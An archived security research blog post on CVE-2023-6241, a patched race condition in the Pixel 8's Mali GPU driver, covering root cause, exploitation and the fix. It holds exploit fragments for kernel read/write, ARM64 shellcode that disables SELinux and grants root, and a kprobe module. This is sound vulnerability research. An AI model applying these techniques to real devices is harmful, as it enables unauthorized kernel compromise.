@@ -1,0 +1,408 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Gone in 5 Seconds: How WARN_ON Stole 10 Minutes</title>
+<style>
+body { font-family: -apple-system, "Segoe UI", "Microsoft YaHei", sans-serif; line-height: 1.7; max-width: 900px; margin: 0 auto; padding: 24px; }
+img { max-width: 100%; height: auto; }
+pre { overflow-x: auto; background: #f6f8fa; padding: 12px; }
+code { font-family: Consolas, "Courier New", monospace; }
+table { border-collapse: collapse; }
+th, td { border: 1px solid #ccc; padding: 4px 8px; }
+blockquote { border-left: 4px solid #ddd; margin: 0; padding-left: 12px; color: #555; }
+.meta { color: #555; font-size: 0.9em; }
+.note { color: #777; font-size: 0.85em; }
+</style>
+</head>
+<body>
+<article>
+<h1>Gone in 5 Seconds: How WARN_ON Stole 10 Minutes</h1>
+<p class="meta">来源：<a href="https://starlabs.sg/blog/2025/05-gone-in-5-seconds-how-warn_on-stole-10-minutes/">https://starlabs.sg/blog/2025/05-gone-in-5-seconds-how-warn_on-stole-10-minutes/</a><br>作者：Tan Ze Jian<br>日期：2025-05-30<br>归档日期：2026-12-26（STAR Labs）</p>
+
+<p>As part of my internship at STAR Labs, I was tasked to conduct N-day analysis of CVE-2023-6241. The original PoC can be found <a href="https://github.com/github/securitylab/tree/main/SecurityExploits/Android/Mali/CVE_2023_6241">here</a>, along with the accompanying <a href="https://github.blog/security/vulnerability-research/gaining-kernel-code-execution-on-an-mte-enabled-pixel-8/">write-up</a>.</p>
+<p>In this blog post, I will explain the root cause as well as an alternative exploitation technique used to exploit the page UAF, achieving arbitrary kernel code execution.</p>
+<p>The following exploit was tested on a Pixel 8 running the latest version available prior to the patch.</p>
+<pre><code>shiba:/ $  getprop ro.build.fingerprint 
+google/shiba/shiba:14/UQ1A.240205.004/11269751:user/release-keys
+</code></pre><h2>Root Cause Analysis</h2>
+<p>The bug occurs due to a race condition in the <code>kbase_jit_grow</code> function (<a href="https://android.googlesource.com/kernel/google-modules/gpu/+/9f172bc88cc5ff01c68fbab6f504058dd00138df/mali_kbase/mali_kbase_mem.c#4042"><em>source</em></a>).</p>
+<p>The race window opens when the number of physical pages requested by the caller exceed the number of pages in the <code>kctx</code>’s mempool. The lock will be dropped to allow the mempool to be refilled by the kernel.</p>
+<p>After refilling, the previously calculated <code>old_size</code> value is used for calculation by <code>kbase_mem_grow_gpu_mapping</code>, for mapping the new pages. The code incorrectly assumes that the previous <code>old_size</code> and <code>nents</code> still hold the same value after the while loop below.</p>
+<pre><code>/* Grow the backing */
+old_size = reg-&gt;gpu_alloc-&gt;nents; // previous old_size
+/* Allocate some more pages */
+delta = info-&gt;commit_pages - reg-&gt;gpu_alloc-&gt;nents;
+pages_required = delta;
+...
+while (kbase_mem_pool_size(pool) &lt; pages_required) {
+    int pool_delta = pages_required - kbase_mem_pool_size(pool);
+    int ret;
+    kbase_mem_pool_unlock(pool);
+    spin_unlock(&amp;kctx-&gt;mem_partials_lock);
+    kbase_gpu_vm_unlock(kctx); // lock dropped 
+    ret = kbase_mem_pool_grow(pool, pool_delta, kctx-&gt;task); // race window here
+    kbase_gpu_vm_lock(kctx); // lock reacquired
+    if (ret)
+        goto update_failed;
+    spin_lock(&amp;kctx-&gt;mem_partials_lock);
+    kbase_mem_pool_lock(pool);
+}
+// after race window, actual nents may be greater than the old_size
+...
+ret = kbase_mem_grow_gpu_mapping(kctx, reg, info-&gt;commit_pages,
+					 old_size, mmu_sync_info);
+</code></pre><p>If we were to introduce a page fault via a write instruction to grow the JIT memory region during the race window, the actual number of backing pages (<code>reg-&gt;gpu_alloc-&gt;nents</code>) will be greater than the cached <code>old_size</code>.</p>
+<blockquote>
+<p><em>During a page fault, the page fault handler will map and back physical pages up to the faulting address.</em></p>
+</blockquote>
+<pre><code>-----------------------------
+|   old_size   | FAULT_SIZE |
+-----------------------------
+&lt;----------- nents ----------&gt;
+</code></pre><h4>Backing pages</h4>
+<p><code>kbase_jit_grow</code> adds backing pages to the memory region with the line:</p>
+<pre><code>kbase_alloc_phy_pages_helper_locked(reg-&gt;gpu_alloc, pool, delta, &amp;prealloc_sas[0])
+</code></pre><p>The <code>delta</code> argument is the cached value saved before the race window, which has the same value as <code>old_size</code>. When we look at the <code>kbase_alloc_phy_pages_helper_locked</code> function, it references the new <code>reg-&gt;gpu_alloc-&gt;nents</code> value instead, and uses it as the start offset to add <code>delta</code> pages (<a href="https://android.googlesource.com/kernel/google-modules/gpu/+/9f172bc88cc5ff01c68fbab6f504058dd00138df/mali_kbase/mali_kbase_mem.c#2676">source</a>). In other words, physical backing pages are allocated from offset <code>nents</code> to <code>nents + delta</code></p>
+<h4>Mapping pages</h4>
+<p><code>kbase_jit_grow</code> then tries to map the pages with:</p>
+<pre><code>kbase_mem_grow_gpu_mapping(kctx, reg, info-&gt;commit_pages, old_size, mmu_sync_info)
+</code></pre><p>When mapping the new pages, <code>kbase_mem_grow_gpu_mapping</code> calculates <code>delta</code> as <code>info-&gt;commit_pages - old_size</code> and starts mapping <code>delta</code> pages starting from <code>old_size</code>. Since <code>kbase_mem_grow_gpu_mapping</code> does not ‘know’ that the region’s actual <code>nents</code> have increased, it will fail to map the last <code>FAULT_SIZE</code> pages.</p>
+<pre><code>Expectation:
+----------------------------------
+|   old_size   |      delta      |
+---------------------------------
+
+Reality:
+-----------------------------------------------
+|   old_size   | FAULT_SIZE |      delta      |
+-----------------------------------------------
+                    or
+-----------------------------------------------
+|   old_size   |      delta      | FAULT_SIZE |
+-----------------------------------------------
+&lt;----------------- backed --------------------&gt;
+&lt;----------- mapped ------------&gt; &lt;- unmapped &gt; 
+</code></pre><p>We will now end up with a state where the right portion of the memory region is unmapped but backed by physical pages.</p>
+<h2>Exploit</h2>
+<p>In order to make this exploitable, we need to first understand how the Mali driver handles shrinking and freeing of memory regions.</p>
+<blockquote>
+<p><em>The original <a href="https://github.blog/security/vulnerability-research/gaining-kernel-code-execution-on-an-mte-enabled-pixel-8/#exploiting-ghsl-2023-005">writeup</a> explains it pretty well.</em></p>
+</blockquote>
+<p>The idea is to create a memory region in which a portion remains unmapped while the surrounding areas are still mapped. This configuration causes the shrinking routine to skip unmapping that specific portion, even if its backing page is marked for release.</p>
+<p>To achieve that, we can introduce a second fault near the end of the existing memory region to fulfil the criteria.</p>
+<pre><code>--------------------------------------------------------------
+|   old_size   |      delta      | FAULT_SIZE | second fault |
+--------------------------------------------------------------
+&lt;----------- mapped ------------&gt; &lt;- unmapped &gt;&lt;-- mapped ---&gt;
+</code></pre><p>After which, we shrink the memory region, which causes the GPU to start unmapping after <code>final_size</code>. The Mali driver will skip unmapping mappings in <code>PTE1</code> since it is unmapped and invalid. When it reaches <code>PTE2</code>, since the 1st entry in <code>PTE2</code> is invalid as the corresponding address is unmapped, <code>kbase_mmu_teardown_pgd_pages</code> will skip unmapping the next 512 virtual pages. However, that should not have been the case since there are still valid PTEs that needs to be unmapped.</p>
+<pre><code>&lt;------------ final_size ------------&gt;&lt;----- free pages -----&gt;
+--------------------------------------------------------------
+|             mapped             |  unmapped  |    mapped    |
+--------------------------------------------------------------
+                                 |-- PTE1 --|-- PTE2 --|
+                                               &lt;---*---&gt;
+                                         
+*region skipped unmapping but backing pages are freed
+</code></pre><p>We can set <code>FAULT_SIZE</code> to be 0x300 pages, such that it occupies slightly more than 1 last level PTE (<em>can hold 0x200 pages</em>). Hence, there will be a portion of the memory in <code>second_fault</code> that remains mapped after shrinking. However, all the physical pages after <code>final_size</code> are freed.</p>
+<p>At this point, we are still able to access this invalid mapped region (<code>write_addr = corrupted_jit_addr + (THRESHOLD) * 0x1000</code>), whose physical page has been freed. We need to reclaim this freed page before it gets consumed by other objects. Our goal is to force 2 virtual memory regions to reference the same physical page</p>
+<ol>
+<li>Mass allocate and map memory regions from the GPU</li>
+<li>Write a magic value into the region where the memory is mapped to a freed page.</li>
+<li>Scan all the allocated regions in (1) for the magic value to find which physical page has been reused.</li>
+</ol>
+<p>Now we know that the <code>write_addr</code> and <code>reused_addr</code> both reference the same physical page</p>
+<pre><code>create_reuse_regions(mali_fd, &amp;(reused_regions[0]), REUSE_REG_SIZE);
+value = TEST_VAL;
+write_addr = corrupted_jit_addr + (THRESHOLD) * 0x1000;
+LOG("writing to gpu_va %lx\n", write_addr);
+write_to(mali_fd, &amp;write_addr, &amp;value, command_queue, &amp;kernel);
+uint64_t reused_addr = find_reused_page(&amp;(reused_regions[0]), REUSE_REG_SIZE);
+if (reused_addr == -1) {
+  err(1, "Cannot find reused page\n");
+}
+</code></pre><h3>Arbitrary R/W</h3>
+<p>At this point, we have a state where we hold 2 memory regions(<code>write_addr</code> &amp; <code>reused_addr</code>) that reference the same physical page. Our next goal is to turn this overlapping page into a stronger arbitrary read and write primitive.</p>
+<p>The original exploit reuses the freed page by spraying Mali GPU’s PGDs. Since we are able to read and write access to the freed page, we are able to control a PTE within the newly allocated PGD. This allows us to change the backing page of our reserved buffer to point to any memory region, and subsequently use it to modify kernel functions.</p>
+<blockquote>
+<p><em>Details explained in the original <a href="https://github.blog/security/vulnerability-research/corrupting-memory-without-memory-corruption/#breaking-out-of-the-context">writeup</a></em></p>
+</blockquote>
+<p>There were a few interesting things to note in how Mali handles memory allocations, according to the writeup:</p>
+<ol>
+<li>Memory allocations of physical pages for Mali drivers are done in tiers.
+<ul>
+<li>It first draws from the context pool, followed by the device pool. If both pools are unable to fulfil the request, it will then request for pages from the kernel buddy allocator.</li>
+</ul>
+</li>
+<li>The GPU’s PGD allocations are requested from <code>kbdev</code> mempool, which is the device’s mempool.</li>
+</ol>
+<p>Hence, the original exploit presented a technique to reliably place a free page into the <code>kbdev</code> pool for allocation of PGDs to reuse:</p>
+<ol>
+<li>Allocate some pages from the GPU (used for spraying PGDs)</li>
+<li>Allocate <code>MAX_POOL_SIZE</code> pages</li>
+<li>Free <code>MAX_POOL_SIZE</code> pages</li>
+<li>Free our UAF page (<code>reused_addr</code>) into <code>kbdev</code> mempool</li>
+<li>Map and write to the allocated pages in (1), which will cause the allocation of new PGDs in the GPU. Hopefully, it reuses the page referenced by <code>reused_addr</code></li>
+<li>Scan the memory region from <code>write_addr</code> to find PTEs.</li>
+</ol>
+<p>The exploit is now able to control the physical backing pages of the reserved pages in (1) just by modifying the PTEs and subsequently achieving arbitrary r/w.</p>
+<blockquote>
+<p><em>Check the device’s <code>MAX_POOL_SIZE</code> from:</em></p>
+<pre><code>shiba:/ $ cat /sys/module/mali_kbase/drivers/platform\:mali/1f000000.mali/mem_pool_max_size
+16384 16384 16384 16384
+</code></pre></blockquote>
+<h3>Other Pathways</h3>
+<p>My mentor Peter suggested that I utilise the Page UAF primitive to explore other kernel exploitation techniques.</p>
+<p>To achieve that, we first need to get the freeing page out of GPU’s control. We can modify the original exploit to drain <code>2 * MAX_POOL_SIZE pages</code> instead, which fills up both the context and device mempool. This causes the subsequent freed page to be returned directly to the kernel buddy allocator instead of being retained within the Mali driver.</p>
+<p>We are now able to use the usual Linux kernel exploit techniques to spray kernel objects. I originally tried to start by spraying <code>pipe_buffer</code> since it is commonly used in other exploits and is user controllable. However, I was unable to get the objects to reuse the UAF page reliably. I then came across the <a href="https://ptr-yudai.hatenablog.com/entry/2023/12/08/093606">Dirty Pagetable</a> technique used by <a href="https://x.com/ptryudai">ptr-yudai</a> which worked well for me. This technique is very similar to that used in the original exploit, except that it operates outside of the GPU.</p>
+<p>We first <code>mmap</code> a large memory region in the virtual address space. These virtual memory regions will not be backed by any physical pages until memory accesses are performed on it.</p>
+<pre><code>void* page_spray[N_PAGESPRAY];
+for (int i=0; i &lt; N_PAGESPRAY; i++) {
+  page_spray[i] = mmap(NULL, 0x8000, PROT_READ | PROT_WRITE, MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+}
+</code></pre><p>Use the technique explained above to send the UAF page back to the kernel</p>
+<pre><code>uint64_t drain = drain_mem_pool(mali_fd); // allocate 2x pool-size worth of pages
+release_mem_pool(mali_fd, drain); // free all the pages allocated above
+mem_commit(mali_fd, reused_addr, 0); // page freed here should be sent back to the kernel buddy allocator
+</code></pre><p>When we perform a write to the mapped regions, it will cause new allocations of page table in the last level. The respective PTEs will also be filled. Hopefully, the page table allocation will draw the UAF page released from the GPU.</p>
+<pre><code>// Reclaim freed page with pagetable s.t. when we read from write_addr, we should see PTEs
+puts("[+] Spraying PTEs...");
+for (int i = 0; i &lt; N_PAGESPRAY; i++) {
+  for (int j = 0; j &lt; 8; j++) {
+    *(int*)(page_spray[i] + j * 0x1000) = 8 * i + j; // mark each region with a unique id so that we can identify later
+  }
+}
+</code></pre><p>Now we need to find a way to identify a pair of <code>mmap</code>-ed buffer and its corresponding PTE. We can corrupt a PTE and try to read from it. Since we have a unique ID written in each of the buffers, we can quickly identify which region has been corrupted.</p>
+<pre><code>// Overwrite the first PTE with the second PTE -&gt; 2 regions in page_spray will now have the same backing page
+uint64_t first_pte_val = read_from(mali_fd, &amp;write_addr, command_queue, &amp;kernel);
+if (first_pte_val == TEST_VAL) {
+  err(1, "[!] pte spray failed\n");
+}
+uintptr_t second_pte_addr = write_addr + 8;
+uint64_t second_pte_val = read_from(mali_fd, &amp;second_pte_addr, command_queue, &amp;kernel);
+write_to(mali_fd, &amp;write_addr, &amp;second_pte_val, command_queue, &amp;kernel);
+usleep(10000);
+// Iterate through all the regions using the id, to find which region is corrupted
+void* corrupted_mapping_addr = 0;
+for (int i = 0; i &lt; N_PAGESPRAY; i++) {
+  for (int j = 0; j &lt; 8; j++) {
+    void* addr = (page_spray[i] + j * 0x1000);
+    if (*(int*)addr != 8 * i + j) {
+      printf("[+] Found corrupted mapping @ %lx : %d\n", (uintptr_t)addr, 8 * i + j);
+      corrupted_mapping_addr = addr;
+    }
+  }
+}
+if (corrupted_mapping_addr == 0) {
+  err(1, "[!] Unable to find overlapped mapping\n");
+}
+</code></pre><p>At this point, we have read and write access to <code>corrupted_mapping_addr</code> from the user space, and more importantly, we can change its physical backing page by controlling the PTE at <code>write_addr</code> from OpenCL APIs. In other words, we can read and write anywhere in the kernel memory!</p>
+<p>Since there is the kernel text section is always loaded at the same physical address for this Pixel version, we can easily overwrite the kernel functions to inject shellcode.</p>
+<p>For example, the stub below modifies the PTE to point to a physical address at offset <code>write_loc</code>, allowing changes in <code>overwrite_addr</code> to be mirrored in the actual physical page.</p>
+<pre><code>// Stub for arbitrary write
+uintptr_t write_loc = ????;
+char contents_to_write[] = {};
+uintptr_t modified_pte = ((KERNEL_BASE + write_loc) &amp; ~0xfff) | 0x8000000000000067;
+write_to(mali_fd, &amp;write_addr, &amp;modified_pte, command_queue, &amp;kernel);
+usleep(10000);
+void* overwrite_addr = (void*)(corrupted_mapping_addr + (write_loc &amp; 0xfff));
+memcpy(overwrite_addr, contents_to_write, sizeof(contents_to_write));
+</code></pre><h3>Privilege Escalation</h3>
+<p>To complete the exploit, we need to set SELinux to the permissive state and gain root. I chose to reuse the existing methods used in the original exploit.</p>
+<h4>Bypass SELinux</h4>
+<blockquote>
+<p><em>This is a pretty good <a href="https://klecko.github.io/posts/selinux-bypasses/">article</a> which explains common ways to bypass SELinux on Android</em></p>
+</blockquote>
+<p>The simplest way to bypass SELinux on this device is to overwrite the <code>state-&gt;enforcing</code> value to <code>false</code>. To achieve this, we can overwrite the <code>avc_denied</code> function in kernel text to always grant all permission requests, even if it was originally supposed to be denied.</p>
+<p>The first argument of avc_denied is the <code>selinux_state</code>,</p>
+<pre><code>static noinline int avc_denied(struct selinux_state *state,
+			       u32 ssid, u32 tsid,
+			       u16 tclass, u32 requested,
+			       u8 driver, u8 xperm, unsigned int flags,
+			       struct av_decision *avd)
+</code></pre><p>Hence, we can use it to overwrite into the <code>enforcing</code> field   with the shellcode:</p>
+<pre><code>strb wzr, [x0]     // set selinux_state-&gt;enforcing to false
+mov x0, #0         // grants the request
+ret
+</code></pre>armasm<h4>Root</h4>
+<p>Like many other linux exploits, we can achieve <code>root</code> by calling <code>commit_creds(&amp;init_cred)</code>. Since <code>sel_read_enforce</code> can be invoked when we read from <code>/sys/fs/selinux/enforce</code>, we overwrite the function with the shellcode:</p>
+<pre><code>adrp x0, init_cred
+add x0, x0, :lo12:init_cred
+adrp x8, commit_creds
+add x8, x8, :lo12:commit_creds
+stp x29, x30, [sp, #-0x10]
+blr x8
+ldp x29, x30, [sp], #0x10
+ret
+</code></pre>armasm<p>We can combine everything we’ve got so far to exploit the Pixel 8 successfully from the unprivileged <code>untrusted_app_27</code> context. Unfortunately, the exploit takes quite a while to complete (around 10 minutes from my testing).</p>
+<p><img alt="" src="../images/starlabs-dirty-pagetable/01.png"/></p>
+<h3>‘Fix’ delay</h3>
+<p>To understand why the exploit has a 10 minute delay, we can check kmsg for logs. There were a lot of warnings thrown with the same stack dump.</p>
+<pre><code>&lt;4&gt;[ 1881.358317][ T8672] ------------[ cut here ]------------
+&lt;4&gt;[ 1881.363557][ T8672] WARNING: CPU: 8 PID: 8672 at ../private/google-modules/gpu/mali_kbase/mmu/mali_kbase_mmu.c:2429 mmu_insert_pages_no_flush+0x2f8/0x76c [mali_kbase]
+&lt;4&gt;[ 1881.787213][ T8672] CPU: 8 PID: 8672 Comm: poc Tainted: G S      W  OE     5.15.110-android14-11-gcc48824eebe8-dirty #1
+&lt;4&gt;[ 1881.797995][ T8672] Hardware name: ZUMA SHIBA MP based on ZUMA (DT)
+&lt;4&gt;[ 1881.804254][ T8672] pstate: 22400005 (nzCv daif +PAN -UAO +TCO -DIT -SSBS BTYPE=--)
+&lt;4&gt;[ 1881.811905][ T8672] pc : mmu_insert_pages_no_flush+0x2f8/0x76c [mali_kbase]
+&lt;4&gt;[ 1881.818856][ T8672] lr : mmu_insert_pages_no_flush+0x2e4/0x76c [mali_kbase]
+&lt;4&gt;[ 1881.825813][ T8672] sp : ffffffc022e53880
+&lt;4&gt;[ 1881.829810][ T8672] x29: ffffffc022e53940 x28: ffffffd6e2e55378 x27: ffffffc01f26d0a8
+&lt;4&gt;[ 1881.837639][ T8672] x26: 000000000000caec x25: 00000000000000cb x24: 0000000000000001
+&lt;4&gt;[ 1881.845462][ T8672] x23: ffffff892fd0b000 x22: 00000000000001ff x21: 00000000000000ca
+&lt;4&gt;[ 1881.853287][ T8672] x20: ffffff8019cf0000 x19: 000000089ad27000 x18: ffffffd6e603c4d8
+&lt;4&gt;[ 1881.861111][ T8672] x17: ffffffd6e53d9690 x16: 000000000000000a x15: 0000000000000401
+&lt;4&gt;[ 1881.868936][ T8672] x14: 0000000000000401 x13: 0000000000007ff3 x12: 0000000000000f02
+&lt;4&gt;[ 1881.876760][ T8672] x11: 000000000000ffff x10: 0000000000000f02 x9 : 000ffffffd6e2e55
+&lt;4&gt;[ 1881.884584][ T8672] x8 : 004000089ad26743 x7 : ffffffc022e539a0 x6 : 0000000000000000
+&lt;4&gt;[ 1881.892410][ T8672] x5 : 000000000000caec x4 : 0000000000001ff5 x3 : 004000089ad27743
+&lt;4&gt;[ 1881.900234][ T8672] x2 : 0000000000000003 x1 : 0000000000000000 x0 : 004000089ad27743
+&lt;4&gt;[ 1881.908060][ T8672] Call trace:
+&lt;4&gt;[ 1881.911188][ T8672]  mmu_insert_pages_no_flush+0x2f8/0x76c [mali_kbase]
+&lt;4&gt;[ 1881.917796][ T8672]  kbase_mmu_insert_pages+0x48/0x9c [mali_kbase]
+&lt;4&gt;[ 1881.923968][ T8672]  kbase_mem_grow_gpu_mapping+0x58/0x68 [mali_kbase]
+&lt;4&gt;[ 1881.930486][ T8672]  kbase_jit_allocate+0x4e0/0x804 [mali_kbase]
+&lt;4&gt;[ 1881.936488][ T8672]  kcpu_queue_process+0xcb4/0x1644 [mali_kbase]
+&lt;4&gt;[ 1881.942574][ T8672]  kbase_csf_kcpu_queue_enqueue+0x1678/0x1d9c [mali_kbase]
+&lt;4&gt;[ 1881.949615][ T8672]  kbase_kfile_ioctl+0x3750/0x6e40 [mali_kbase]
+&lt;4&gt;[ 1881.955701][ T8672]  kbase_ioctl+0x6c/0x104 [mali_kbase]
+&lt;4&gt;[ 1881.961004][ T8672]  __arm64_sys_ioctl+0xa4/0x114
+&lt;4&gt;[ 1881.965695][ T8672]  invoke_syscall+0x5c/0x140
+&lt;4&gt;[ 1881.970134][ T8672]  el0_svc_common.llvm.10074779959175133548+0xb4/0xf0
+&lt;4&gt;[ 1881.976741][ T8672]  do_el0_svc+0x24/0x84
+&lt;4&gt;[ 1881.980740][ T8672]  el0_svc+0x2c/0xa4
+&lt;4&gt;[ 1881.984477][ T8672]  el0t_64_sync_handler+0x68/0xb4
+&lt;4&gt;[ 1881.989347][ T8672]  el0t_64_sync+0x1b0/0x1b4
+&lt;4&gt;[ 1881.993693][ T8672] ---[ end trace 52f32383958e509a ]---
+</code></pre><p>It seems that the faulting line is at <code>../private/google-modules/gpu/mali_kbase/mmu/mali_kbase_mmu.c:2429</code> in the <code>mmu_insert_pages_no_flush</code> function. In the source code, we see that <code>WARN_ON</code> is called within the loop, which matches what we see in kmsg.</p>
+<pre><code>for (i = 0; i &lt; count; i++) {
+	unsigned int ofs = vindex + i;
+	u64 *target = &amp;pgd_page[ofs];
+
+	/* Warn if the current page is a valid ATE
+		* entry. The page table shouldn't have anything
+		* in the place where we are trying to put a
+		* new entry. Modification to page table entries
+		* should be performed with
+		* kbase_mmu_update_pages()
+		*/
+	WARN_ON((*target &amp; 1UL) != 0); // this warning is the instruction that takes forever
+
+	*target = kbase_mmu_create_ate(kbdev,
+		phys[i], flags, cur_level, group_id);
+
+	/* If page migration is enabled, this is the right time
+		* to update the status of the page.
+		*/
+	if (kbase_is_page_migration_enabled() &amp;&amp; !ignore_page_migration &amp;&amp;
+		!is_huge(phys[i]) &amp;&amp; !is_partial(phys[i]))
+		kbase_mmu_progress_migration_on_insert(phys[i], reg, mmut,
+								insert_vpfn + i);
+}
+</code></pre><p>The warning is triggered when the page table entry (<code>target</code>) at a given virtual address is already valid, which means that the code is inserting into an address range that’s already mapped.</p>
+<p>This warning is used as a safeguard to catch unexpected behavior where a new page mapping is being inserted over an existing one without proper invalidation. Although this doesn’t stop the mapping from being overwritten, the warning triggers expensive kernel logging and stack trace dump, especially if the logs are redirected to user space. Under normal circumstances, this scenario should not occur and the function should return without much delay.</p>
+<p>Why does this occur only in our exploit?</p>
+<p>Recall in the first race condition, if the race condition did succeed, the page fault handler would have already mapped <code>FAULT_SIZE</code> pages after <code>old_size</code>. However, as <code>kbase_mem_grow_gpu_mapping</code> uses the cached <code>old_size</code> as the starting offset to map <code>delta</code> pages, there will be an overlap of <code>FAULT_SIZE</code> pages which triggers the warning. The cost of logging each warning significantly slows down our exploit.</p>
+<pre><code>&lt;----- already mapped ------&gt;
+-----------------------------
+|   old_size   | FAULT_SIZE |
+-----------------------------
+                &lt;-------delta------&gt;
+                &lt;-- WARN ---&gt;
+</code></pre><p>However, we cannot reduce the <code>FAULT_SIZE</code> much as the number of pages has to be more than the size of a last level PTE, as mentioned above. Unfortunately, I was not able to find other ways to skip the check solely through the exploit.</p>
+<p>Nonetheless, I was able to write a loadable kernel module to skip the warning to speed up my testing. We can use kprobe to skip the branch to <code>0x84C2C</code>, which effectively stops the delay entirely.</p>
+<p><img alt="" src="../images/starlabs-dirty-pagetable/02.png"/></p>
+<pre><code>// LKM to skip mmu_insert_pages_no_flush warning
+ #define pr_fmt(fmt) "%s: " fmt, __func__
+
+ #include &lt;linux/kernel.h&gt;
+ #include &lt;linux/module.h&gt;
+ #include &lt;linux/kprobes.h&gt;
+ 
+ #define MAX_SYMBOL_LEN	64
+ static char symbol[MAX_SYMBOL_LEN] = "mmu_insert_pages_no_flush";
+ module_param_string(symbol, symbol, sizeof(symbol), 0644);
+ 
+ static struct kprobe kp = {
+	.symbol_name = symbol,
+	.offset = 0x27c,
+ };
+ 
+ static int __kprobes handler_pre(struct kprobe *p, struct pt_regs *regs)
+ {
+	instruction_pointer_set(regs, instruction_pointer(regs) + 4);
+	return 1;
+ }
+
+ 
+ static int __init kprobe_init(void)
+ {
+	 int ret;
+	 kp.pre_handler = handler_pre;
+	 ret = register_kprobe(&amp;kp);
+	 if (ret &lt; 0) {
+		 pr_err("register_kprobe failed, returned %d\n", ret);
+		 return ret;
+	 }
+	 pr_info("Planted kprobe at %p\n", kp.addr);
+	 return 0;
+ }
+ 
+ static void __exit kprobe_exit(void)
+ {
+	 unregister_kprobe(&amp;kp);
+	 pr_info("kprobe at %p unregistered\n", kp.addr);
+ }
+ 
+ module_init(kprobe_init)
+ module_exit(kprobe_exit)
+ MODULE_LICENSE("GPL");
+ 
+</code></pre><p>With the kernel module running in the background, the exploit was able to run in &lt;5s. Amazing how just one line of code can slow the exploit down by 120x!</p>
+<h2>Bug Fix</h2>
+<p>The <a href="https://android.googlesource.com/kernel/google-modules/gpu/+/0ff2be2a2bb33093a47fcc173fa92c97dad3fe38%5E%21/#F0">patch</a> introduced in the commit <code>0ff2be2a2bb33093a47fcc173fa92c97dad3fe38</code> added a check to fix the bug.</p>
+<pre><code>diff --git a/mali_kbase/mali_kbase_mem.c b/mali_kbase/mali_kbase_mem.c
+index 9de0893..5547bef 100644
+--- a/mali_kbase/mali_kbase_mem.c
++++ b/mali_kbase/mali_kbase_mem.c
+
+@@ -4066,9 +4066,6 @@
+ 	if (reg-&gt;gpu_alloc-&gt;nents &gt;= info-&gt;commit_pages)
+ 		goto done;
+ 
+-	/* Grow the backing */
+-	old_size = reg-&gt;gpu_alloc-&gt;nents;
+-
+ 	/* Allocate some more pages */
+ 	delta = info-&gt;commit_pages - reg-&gt;gpu_alloc-&gt;nents;
+ 	pages_required = delta;
+@@ -4111,6 +4108,17 @@
+ 		kbase_mem_pool_lock(pool);
+ 	}
+ 
++	if (reg-&gt;gpu_alloc-&gt;nents &gt;= info-&gt;commit_pages) { 
++		kbase_mem_pool_unlock(pool);
++		spin_unlock(&amp;kctx-&gt;mem_partials_lock);
++		dev_info(
++			kctx-&gt;kbdev-&gt;dev,
++			"JIT alloc grown beyond the required number of initially required pages, this grow no longer needed.");
++		goto done;
++	}
++
++	old_size = reg-&gt;gpu_alloc-&gt;nents;
++	delta = info-&gt;commit_pages - old_size;
+ 	gpu_pages = kbase_alloc_phy_pages_helper_locked(reg-&gt;gpu_alloc, pool,
+ 			delta, &amp;prealloc_sas[0]);
+ 	if (!gpu_pages) {
+</code></pre>diff<p>It first checks if the actual number of backing pages is greater than the request’s <code>commit_pages</code> after the race window. If the grow is not needed, the function will return early, skipping the function that maps the <code>delta</code> pages.</p>
+<p>It also recalculates the <code>old_size</code> after the race window instead of using the cached value.</p>
+<h2>References</h2>
+<ul>
+<li><a href="https://github.blog/security/vulnerability-research/gaining-kernel-code-execution-on-an-mte-enabled-pixel-8/">https://github.blog/security/vulnerability-research/gaining-kernel-code-execution-on-an-mte-enabled-pixel-8/</a></li>
+<li><a href="https://ptr-yudai.hatenablog.com/entry/2023/12/08/093606">https://ptr-yudai.hatenablog.com/entry/2023/12/08/093606</a></li>
+<li><a href="https://github.com/star-sg/OBO/blob/main/2024/Day%201/GPUAF%20-%20Using%20a%20general%20GPU%20exploit%20tech%20to%20attack%20Pixel8.pdf">https://github.com/star-sg/OBO/blob/main/2024/Day%201/GPUAF%20-%20Using%20a%20general%20GPU%20exploit%20tech%20to%20attack%20Pixel8.pdf</a></li>
+</ul>
+
+</article>
+</body>
+</html>
